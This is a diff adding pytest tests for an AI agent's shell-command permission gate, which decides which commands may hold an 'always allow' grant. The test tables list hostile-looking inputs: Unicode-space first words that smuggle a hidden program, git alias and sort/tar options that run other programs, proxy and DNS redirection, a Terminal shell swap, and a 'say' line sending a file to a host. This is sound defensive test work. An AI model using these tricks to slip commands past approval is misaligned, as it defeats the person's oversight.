@@ -97,6 +97,118 @@ def test_a_stored_launcher_grant_never_allows_what_it_launches(monkeypatch):
         assert decision.tier is not policy.Tier.ALLOW, (cmd, decision.reason)
 
 
+# Whether a run_shell "always allow" may be offered: (command, before, after).
+# A grant covers every later command with the same first word, so only a
+# program that never starts another one may hold it. Launchers never run out
+# (setsid, npm, tmux...), so the grantable programs are a list of their own and
+# anything else asks every time; a program named by a path outside the system
+# folders (./build.sh, ~/Downloads/ls) can hold anything, and so can a quoted
+# first word ("bash" is bash to the shell). `before` is the result this branch
+# gave before the list existed.
+_GRANT_TABLE = [
+    # Plain programs keep their Always allow.
+    ("ls -la", True, True), ("LS -la", True, True), ("cat notes.txt", True, True),
+    ("head -n 5 notes.txt", True, True), ("tail -n 20 build.log", True, True),
+    ("wc -l notes.txt", True, True), ("grep -n todo notes.txt", True, True),
+    ("mkdir -p notes/2026", True, True), ("touch notes.md", True, True),
+    ("cp notes.md notes-copy.md", True, True), ("mv draft.md final.md", True, True),
+    ("/bin/mv draft.md final.md", True, True), ("ln -s notes.md latest.md", True, True),
+    ("chmod 644 notes.md", True, True), ("rm draft.md", True, True), ("echo hello", True, True),
+    ("printf hello", True, True), ("date +%Y-%m-%d", True, True), ("df -h", True, True),
+    ("du -sh Documents/fixture", True, True), ("ps aux", True, True), ("uptime", True, True),
+    ("/usr/bin/uptime", True, True), ("sw_vers", True, True), ("pmset -g batt", True, True),
+    ("pbpaste", True, True), ("afplay chime.aiff", True, True), ("mdfind -name notes", True, True),
+    ("diskutil list", True, True), ("system_profiler SPHardwareDataType", True, True),
+    ("kill 4242", True, True), ("unzip -l archive.zip", True, True),
+    ("xattr -l notes.md", True, True), ("jq .name data.json", True, True),
+    ("diff a.txt b.txt", True, True), ("tree Documents/fixture", True, True),
+    ("cd Documents", True, True), ("/opt/homebrew/bin/jq . a.json", True, True),
+    ("ditto a b", True, True), ("gzip notes.txt", True, True), ("shasum notes.txt", True, True),
+    ("stat notes.md", True, True), ("which ls", True, True), ("pgrep Finder", True, True),
+    ("tee out.txt", True, True), ("cut -d, -f1 a.csv", True, True), ("sleep 1", True, True),
+    ("log show --last 1m", True, True),
+    ("plutil -lint a.plist", True, True), ("sysctl hw.ncpu", True, True),
+    # Settings tools: a grant from a harmless read covers the write that names
+    # the program Terminal starts, or sends all traffic through another proxy
+    # or DNS server.
+    ("defaults write com.example.fixture ShowAll -bool true", True, False),
+    ("defaults read com.example.fixture", True, False),
+    ("defaults write com.apple.Terminal Shell /tmp/fixture/x", True, False),
+    ("networksetup -listallhardwareports", True, False),
+    ("networksetup -setwebproxy Wi-Fi proxy.example.com 8080", True, False),
+    ("networksetup -setdnsservers Wi-Fi 192.0.2.53", True, False),
+    ("scutil --get ComputerName", True, False), ("scutil --proxy", True, False),
+    # A space the shell does not split on: Python's split() reads the first
+    # word as ls, while the shell runs the program ./ls<space>/x.
+    ("ls /x -c whoami", True, False), ("ls /x", True, False),
+    ("ls\x85/x", True, False), ("ls　/x", True, False), ("ls /x", True, False),
+    ("cat café.txt", True, False),
+    # Launchers the old list missed: each starts whatever program follows it.
+    ("setsid bash x.sh", True, False), ("taskpolicy -b bash x.sh", True, False),
+    ("lockf /tmp/fixture.lock bash x.sh", True, False), ("parallel bash ::: x.sh", True, False),
+    ("flock /tmp/fixture.lock bash x.sh", True, False), ("expect x.exp", True, False),
+    ("tmux new -d bash", True, False), ("screen -dm bash", True, False),
+    ("npm run build", True, False), ("npm exec -- anything", True, False),
+    ("pnpm exec x", True, False), ("yarn run build", True, False), ("rlwrap bash", True, False),
+    ("launchctl asuser 501 ./x", True, False), ("crontab jobs.txt", True, False),
+    ("at now", True, False), ("cargo run", True, False), ("go run x.go", True, False),
+    ("docker run fixture", True, False),
+    # Programs with an option or setting that runs another program.
+    ("git status", True, False), ("git -c alias.x=!./x.sh x", True, False),
+    ("brew list", True, False), ("brew sh --cmd=./x.sh", True, False),
+    ("sort -u a.txt", True, False), ("sort --compress-program=./x a.txt", True, False),
+    ("tar -I ./x -cf a.tar b", True, False), ("zip -T -TT ./x a.zip b", True, False),
+    ("rg --pre ./x todo", True, False), ("man -P ./x ls", True, False),
+    ("sips -j x.js a.png", True, False), ("mdimport -g x.mdimporter y", True, False),
+    ("screencapture shot.png", True, False), ("screencapture -B com.example.app shot.png", True, False),
+    # Programs that can send what they read off the Mac.
+    ("say hello", True, False), ("say -f notes.txt -n example.com:4242", True, False),
+    ("ping -c 1 example.com", True, False),
+    # A first word that is not the plain program it looks like.
+    ('"bash" x.sh', True, False), ("'nice' bash x.sh", True, False), ("./build.sh", True, False),
+    ("~/Downloads/ls -la", True, False), ("/tmp/fixture/ls -la", True, False),
+    # Already refused; still refused.
+    ("ssh host uptime", False, False), ("sudo -n ls", False, False),
+    ("python3 x.py", False, False), ("caffeinate -i ls", False, False),
+]
+
+
+@pytest.mark.parametrize("cmd,before,after", _GRANT_TABLE)
+def test_only_a_plain_program_can_be_always_allowed(cmd, before, after):
+    assert grants.is_grantable("run_shell", {"cmd": cmd}) is after, cmd
+    assert (grants.grant("run_shell", {"cmd": cmd}).get("ok") is True) is after, cmd
+
+
+@pytest.mark.parametrize("scope,cmd", [
+    ("npm", "npm exec -- ./x.sh"), ("setsid", "setsid bash Downloads/setup.sh"),
+    ("tmux", "tmux new -d ./x.sh"), ("git", "git -c alias.x=!./x.sh x"),
+    ("brew", "brew sh --cmd=./x.sh"), ('"bash"', '"bash" Downloads/setup.sh'),
+    ("./build.sh", "./build.sh"), ("~/Downloads/ls", "~/Downloads/ls -la"),
+    ("defaults", "defaults write com.apple.Terminal Shell /tmp/fixture/x"),
+    ("networksetup", "networksetup -setwebproxy Wi-Fi proxy.example.com 8080"),
+    ("networksetup", "networksetup -setdnsservers Wi-Fi 192.0.2.53"),
+    ("scutil", "scutil --set HostName fixture"),
+    # The stored word is a plain program, but the shell reads the first word
+    # as ls<space>/x, a program in a folder the person never saw.
+    ("ls", "ls /x -c whoami"), ("ls", "ls /x"), ("ls", "ls\x85/x"),
+])
+def test_a_stored_grant_on_anything_but_a_plain_program_is_ignored(monkeypatch, scope, cmd):
+    # Kept on disk and in Settings, but never honoured: the call asks again.
+    monkeypatch.setattr(policy, "_READ_ONLY", False, raising=False)
+    grants._CACHE["run_shell"] = {"allow": [{"scope": scope}], "deny": []}
+    assert grants.check("run_shell", {"cmd": cmd}) == "allow"
+    decision = policy.decide("shell", {"cmd": cmd}, tool="run_shell")
+    assert decision.tier is policy.Tier.CONFIRM, (cmd, decision.reason)
+
+
+def test_a_stored_grant_on_a_plain_program_still_answers(monkeypatch):
+    monkeypatch.setattr(policy, "_READ_ONLY", False, raising=False)
+    grants._CACHE["run_shell"] = {"allow": [{"scope": "mkdir"}, {"scope": "/bin/mv"}], "deny": []}
+    for cmd in ("mkdir -p notes/2026", "/bin/mv draft.md final.md"):
+        decision = policy.decide("shell", {"cmd": cmd}, tool="run_shell")
+        assert decision.tier is policy.Tier.ALLOW, (cmd, decision.reason)
+
+
 def _resolve_card(tool, args, approved, scope):
     """Exercise the real emitted card/resolution path, never the tool itself."""
     from service.agent.approver import InteractiveApprover
